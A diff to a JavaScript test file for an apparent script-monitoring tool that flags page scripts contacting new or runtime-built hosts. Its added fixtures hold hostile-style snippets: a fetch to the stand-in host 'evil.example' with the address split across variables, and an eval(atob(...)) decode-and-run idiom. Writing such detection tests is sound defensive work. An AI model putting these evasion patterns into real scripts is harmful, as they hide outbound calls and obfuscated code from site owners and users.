@@ -42,6 +42,8 @@ test('a full-width dot and an IPv6 literal are read as the host a browser contac
   assert.ok(r.names_hosts.includes('evil.example'), r.names_hosts.join(','));
   assert.ok(r.names_hosts.includes('[2001:db8::1]'), r.names_hosts.join(','));
   assert.ok(rowOf('https://cdn.example/a.js', 'fetch(String.fromCodePoint(104,116))').builds_address);
+  assert.ok(rowOf('https://cdn.example/a.js', "var a='https://ev';var b='il.example/c';fetch(a+b)").builds_address, 'split host');
+  assert.ok(!rowOf('https://cdn.example/a.js', "if(location.origin==='http://localhost')dev()").builds_address, 'localhost is not a cut-off host');
 });
 
 test('a new subdomain on a platform that rents subdomains is a new website', () => {
@@ -61,6 +63,12 @@ test('a first-party file in strict mode: a replaced long string is HIGH; a repla
   const blob = (ch) => `var d="${ch.repeat(220)}";run(d)`;
   const lock = page(rowOf(src, blob('a')), { strict: true });
   assert.deepStrictEqual(codesOf(compare(lock, page(rowOf(src, blob('b'))))), ['high:script_changed']);
+  // A per-download token (seen on public stores: a Shopify app proxy's signed values) is a note.
+  const tok = (x) => `var t="${x}";run(t)`;
+  const lt = page(rowOf(src, tok('CgNpexr_GsFelK-Odaka6bPQ8xDuwMbBJf5ws5bfTQrAne1KpKvMmJ5ErEMhb')), { strict: true });
+  assert.deepStrictEqual(codesOf(compare(lt, page(rowOf(src, tok('CoywfWQ17ZWtMX4EJSp1dZ9uizf6zbpnDlDUa7DIOrjamBM-CsUJdTvDbdI5u'))))), []);
+  // ...unless the file now decodes it.
+  assert.deepStrictEqual(codesOf(compare(lt, page(rowOf(src, tok('CoywfWQ17ZWtMX4EJSp1dZ9uizf6zbpnDlDUa7DIOrjamBM-CsUJdTvDbdI5u') + ';eval(atob(t))')))), ['high:script_now_builds_address']);
   const n = page(rowOf(src, 'pay(1001)'), { strict: true });
   assert.deepStrictEqual(codesOf(compare(n, page(rowOf(src, 'pay(2002)')))), []);
 });
